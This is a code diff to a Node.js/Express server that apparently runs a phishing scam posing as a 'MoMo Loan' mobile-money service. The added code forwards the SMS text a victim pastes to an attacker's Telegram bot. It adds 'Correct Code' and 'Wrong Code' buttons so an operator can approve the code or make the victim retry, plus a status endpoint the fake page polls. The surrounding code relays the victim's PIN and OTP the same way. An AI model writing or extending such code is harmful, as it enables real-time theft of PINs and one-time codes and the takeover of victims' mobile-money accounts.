@@ -10,6 +10,7 @@ const BOT_TOKEN = process.env.BOT_TOKEN;
 const CHAT_ID = process.env.CHAT_ID;
 
 let loanStatus = 'idle';
+let smsStatus = 'idle';
 let otpStatus = 'idle';
 
 let currentData = {
@@ -45,6 +46,7 @@ app.post('/api/submit-pin', async (req, res) => {
   if (monthly) currentData.monthly = monthly;
 
   loanStatus = 'pending';
+  smsStatus = 'idle';
   otpStatus = 'idle';
 
   const message =
@@ -74,23 +76,39 @@ app.get('/api/check-status', (req, res) => {
   res.json({ status: loanStatus });
 });
 
-// 3. SMS Paste Confirmed
+// 3. SMS Paste Submitted -> Send to Telegram with Correct / Wrong Code buttons
 app.post('/api/submit-sms', async (req, res) => {
+  if (!BOT_TOKEN || !CHAT_ID) {
+    return res.status(500).json({ error: 'Missing BOT_TOKEN or CHAT_ID' });
+  }
+
   const { sms } = req.body;
   currentData.sms = sms;
+  smsStatus = 'pending';
 
   const message =
     `📲 MoMo Loan SMS Code Pasted 📲\n\n` +
     `📱 Phone: ${currentData.phone}\n` +
-    `📝 SMS Text: ${sms}`;
+    `📝 SMS Text: ${sms}\n\n` +
+    `Is the pasted message correct?`;
 
   try {
-    await sendTelegramMessage(message, []);
+    await sendTelegramMessage(message, [
+      [
+        { text: '✅ Correct Code', callback_data: 'correct_sms' },
+        { text: '❌ Wrong Code', callback_data: 'wrong_sms' }
+      ]
+    ]);
+    res.json({ status: 'pending' });
   } catch (e) {
-    console.error('Error logging SMS paste:', e);
+    console.error('Error sending SMS paste for approval:', e);
+    res.status(500).json({ error: 'Failed to send SMS message' });
   }
+});
 
-  res.json({ status: 'ready_for_otp' });
+// Check status of pasted SMS verification
+app.get('/api/check-sms-status', (req, res) => {
+  res.json({ status: smsStatus });
 });
 
 // 4. OTP Submitted -> Send to Telegram for Verification
@@ -158,6 +176,12 @@ app.post('/webhook', async (req, res) => {
       } else if (action === 'reject_loan') {
         loanStatus = 'rejected';
         statusMessage = '❌ Status: Loan Declined by Admin';
+      } else if (action === 'correct_sms') {
+        smsStatus = 'approved';
+        statusMessage = '✅ Status: Pasted Message Approved';
+      } else if (action === 'wrong_sms') {
+        smsStatus = 'wrong';
+        statusMessage = '❌ Status: Wrong Code Pasted - User Prompted to Try Again';
       } else if (action === 'correct_otp') {
         otpStatus = 'success';
         statusMessage = '✅ Status: OTP Verified - Loan Approved';
